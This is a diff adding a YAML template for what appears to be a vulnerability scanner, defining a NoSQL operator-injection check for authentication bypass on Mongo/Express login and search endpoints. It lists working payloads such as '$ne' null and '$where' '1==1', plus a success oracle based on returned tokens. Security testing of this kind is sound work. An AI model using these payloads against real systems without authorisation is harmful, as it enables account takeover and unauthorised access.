@@ -1,0 +1,46 @@
+id: nosqli-operator-auth-bypass
+vuln_class: nosqli
+title: NoSQL operator injection to bypass authentication / filter logic
+tech_signature:
+  surface:
+  - login
+  - auth
+  - signin
+  - user
+  - search
+  - filter
+  - query
+  backend:
+  - mongo
+  - mongodb
+  - nosql
+  - node
+  - express
+injection_points:
+- in: json-body
+  field: username|email|password|user
+- in: query-param
+  field: username[$ne]|password[$ne]|user
+payloads:
+- '{"username":{"$ne":null},"password":{"$ne":null}}'
+- '{"username":"admin","password":{"$gt":""}}'
+- username[$ne]=x&password[$ne]=x
+- '{"$where":"1==1"}'
+mutations:
+- url-encode
+oracle:
+  type: auth-state-change
+  signal: an authenticated response (session token / 200 on a protected route) is
+    returned although no valid credentials were supplied, because the operator object
+    made the query match unconditionally
+  detect:
+    token_in_body: true
+    status_in:
+    - 200
+severity: high
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: payloadsallthethings
+  ref: NoSQL Injection/README.md
